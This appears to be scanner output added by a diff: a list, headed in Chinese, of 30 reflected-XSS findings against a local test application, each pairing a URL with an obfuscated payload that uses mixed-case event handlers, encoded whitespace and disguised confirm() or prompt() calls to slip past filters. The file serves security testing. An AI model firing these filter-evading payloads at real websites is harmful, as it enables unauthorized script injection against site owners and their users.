@@ -1,0 +1,32 @@
+潜在漏洞列表 (URL | 参数 | Payload)
+============================================================
+http://127.0.0.1:9090/xss/reflect/onmouseover_unquoted | in | ><d3v%09ONpOintereNTeR%09=%09confirm()>v3dm0s
+http://127.0.0.1:9090/xss/reflect/raw1_fp | in | };a=prompt,a()//\
+http://127.0.0.1:9090/xss/reflect/js3_notags | in | <a%0aOnPOiNTEREnTeR%0a=%0aa=prompt,a()%0dx>v3dm0s
+http://127.0.0.1:9090/xss/reflect/js6_sq_combo1 | in | '};(confirm)()//\
+http://127.0.0.1:9090/xss/reflect/doubq1 | in | <DeTaiLS%09oNpoiNTeReNter+=+[8].find(confirm)>
+http://127.0.0.1:9090/xss/reflect/js6_sq_fp | in | \"%0aAuToFoCUS%0aOnFocuS=(confirm)()%0a\"
+http://127.0.0.1:9090/xss/reflect/basic_in_tag | in | <D3V%0aOnMoUseOvER+=+confirm()>v3dm0s
+http://127.0.0.1:9090/xss/reflect/js6_sq | in | <DETAiLs%0dOnpoInTeReNTEr%09=%09a=prompt,a()>
+http://127.0.0.1:9090/xss/reflect/textarea2_fp | in | <DEtAILs/+/onpOinterENtEr%09=%09a=prompt,a()%0dx//
+http://127.0.0.1:9090/xss/reflect/js4_dq_fp | in | <a%0dONpOINTeReNter+=+(prompt)``>v3dm0s
+http://127.0.0.1:9090/xss/reflect/js4_dq | in | <a/+/OnmoUSEOVer%0a=%0a[8].find(confirm)>v3dm0s
+http://127.0.0.1:9090/xss/reflect/oneclick1 | in | \"%0daUtoFoCuS%0dOnfOcus=confirm()%0d\"
+http://127.0.0.1:9090/xss/reflect/full1 | in | <DetaILs%0dONtoGgLE%0a=%0aconfirm()%0dx//
+http://127.0.0.1:9090/xss/reflect/js3_notags_fp | in | <deTaILS/+/oNPOiNtereNTer%0a=%0aconfirm()//
+http://127.0.0.1:9090/xss/reflect/onmouseover_unquoted_fp | in | ><D3V%0aoNmouSEovER%09=%09confirm()%0dx>v3dm0s
+http://127.0.0.1:9090/xss/reflect/textarea1 | in | <d3v%0aONMOUSeoVEr%09=%09[8].find(confirm)%0dx>v3dm0s
+http://127.0.0.1:9090/xss/reflect/raw1 | in | <htMl%09oNpOINtErenTeR+=+(prompt)``%0dx//
+http://127.0.0.1:9090/xss/reflect/onmouseover_div_unquoted | in | ><hTml%0donPOInTeRentEr+=+a=prompt,a()//
+http://127.0.0.1:9090/xss/reflect/js3 | in | <A/+/oNmOuSeovER%0d=%0d[8].find(confirm)%0dx>v3dm0s
+http://127.0.0.1:9090/xss/reflect/js_script_close | in | <HTmL/+/OnmOUSeoveR+=+(prompt)``>
+http://127.0.0.1:9090/xss/reflect/enc2_fp | in | \";confirm()//
+http://127.0.0.1:9090/xss/reflect/textarea1_fp | in | <HTmL%0donMoUseoVer%09=%09confirm()//
+http://127.0.0.1:9090/xss/reflect/backslash1 | in | <dEtAiLS%0aoNtOGglE+=+a=prompt,a()%0dx//
+http://127.0.0.1:9090/xss/reflect/onmouseover_div_unquoted_fp | in | ><A%09oNpOIntEReNTER%09=%09confirm()%0dx>v3dm0s
+http://127.0.0.1:9090/xss/reflect/enc2 | in | \";confirm()//
+http://127.0.0.1:9090/xss/reflect/onmouseover | in | "><deTaILS%0doNtoggLe%09=%09[8].find(confirm)%0dx>
+http://127.0.0.1:9090/xss/reflect/textarea2 | in | <d3v/+/oNPoINterenteR%0a=%0aa=prompt,a()%0dx>v3dm0s
+http://127.0.0.1:9090/xss/reflect/js3_fp | in | <detAIlS%0aONToGGlE+=+confirm()%0dx>
+http://127.0.0.1:9090/xss/reflect/rs1 | in | <dETAiLs/+/onTOgGlE+=+confirm()//
+http://127.0.0.1:9090/xss/reflect/js3_search_fp | in | </StyLE><a/+/OnMoUsEOvEr%0d=%0da=prompt,a()>v3dm0s
